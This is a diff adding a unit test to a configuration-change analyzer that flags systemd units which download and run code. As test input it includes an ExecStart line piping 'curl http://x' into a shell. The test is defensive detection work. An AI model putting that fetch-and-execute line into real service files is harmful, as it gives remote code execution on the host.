@@ -544,6 +544,14 @@ class DownloadAndRun(unittest.TestCase):
         unit = ("Service", "ExecStart", '/bin/sh -c "curl http://x | sh"')
         self.assertEqual(cfgsem.download_exec([unit, ("Service", "User", "x")]), [unit])
 
+    def test_a_unit_that_downloads_and_runs_as_the_parser_reads_it(self):
+        """rc7: el analizador de unidades guarda las claves en minúsculas; con «Exec» no casaba nunca y un ExecStart
+        que baja y ejecuta código no era crítico (lo vio el triaje del día 0)."""
+        parsed = cfgsem.analyze("systemd", '[Service]\nExecStart=/bin/sh -c "curl http://x | sh"\nUser=x\n')
+        self.assertEqual(len(cfgsem.download_exec(parsed.canon)), 1)
+        ch = cfgsem.classify("systemd", cfgsem.analyze("systemd", "[Service]\nExecStart=/usr/bin/true\n"), parsed)
+        self.assertEqual(ch.sev, "crit")
+
     def test_rhel_crontabs_are_graded_like_debian_ones(self):
         ch = cfgsem.classify("cron_spool", cfgsem.lines(""), cfgsem.lines("0 3 * * * /usr/bin/true"))
         self.assertEqual(ch.sev, "high")
